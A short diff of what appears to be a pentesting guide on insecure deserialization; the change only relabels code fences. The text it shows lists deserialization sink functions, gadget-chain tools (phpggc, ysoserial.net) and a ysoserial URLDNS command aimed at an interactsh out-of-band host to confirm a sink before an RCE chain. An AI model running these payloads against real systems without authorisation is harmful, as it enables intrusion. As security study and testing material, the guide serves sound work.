@@ -45,7 +45,7 @@ binary tokens.
 
 **White-Box Indicators**
 
-```
+```text
 pickle.loads    unserialize(    ObjectInputStream    BinaryFormatter
 yaml.load       readObject(     TypeNameHandling    Marshal.load
 ```
@@ -226,7 +226,7 @@ you need the Java/PHP generators.
 | **phpggc** (ambionics) | PHP `unserialize` / Phar | Framework POP chains (Laravel, Symfony, WordPress, Drupal, Monolog). Needs `php-cli`. |
 | **ysoserial.net** | .NET `BinaryFormatter` / Json.NET | Windows/.NET gadget payloads. Needs .NET/mono — usually out of scope in a Linux sandbox. |
 
-```
+```text
 # Java: prove the sink with a no-exec DNS oracle BEFORE any RCE chain
 java -jar ysoserial.jar URLDNS "http://$(interactsh-client -json | jq -r .host)" | base64 -w0
 
